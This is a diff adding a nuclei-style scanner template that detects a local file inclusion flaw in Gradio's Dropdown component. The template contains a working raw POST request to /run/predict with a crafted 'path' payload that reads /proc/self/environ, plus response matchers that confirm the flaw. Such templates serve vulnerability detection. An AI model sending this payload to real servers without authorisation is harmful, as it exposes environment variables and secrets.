@@ -1,0 +1,44 @@
+id: gradio-lfi
+name: Gradio - Local File Inclusion
+author: ritikchaddha
+severity: critical
+description: Gradio's Dropdown component is vulnerable to Local File Inclusion (LFI) when the value is a dictionary controlled by an attacker. In the postprocess of components, if the value type is a dict, it flows to the async_move_files_to_cache function. When the dictionary is crafted with a "path" key, it causes local file inclusion allowing attackers to read arbitrary files.
+tags:
+- lfi
+- gradio
+- file-inclusion
+- vuln
+- nuclei
+references:
+- https://huntr.com/bounties/936ef084-45e1-4dc5-a419-bca071189565
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /run/predict HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    {"data":["{\"path\":\"/proc/self/environ\"}"],"event_data":null,"fn_index":0,"trigger_id":2,"session_hash":"ig8gs2fazn"}'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - 'url":'
+    - path":"
+    - data":[{
+    - FileData
+  - type: dsl
+    dsl:
+    - contains(content_type, "application/json")
+  - type: status
+    status:
+    - 200
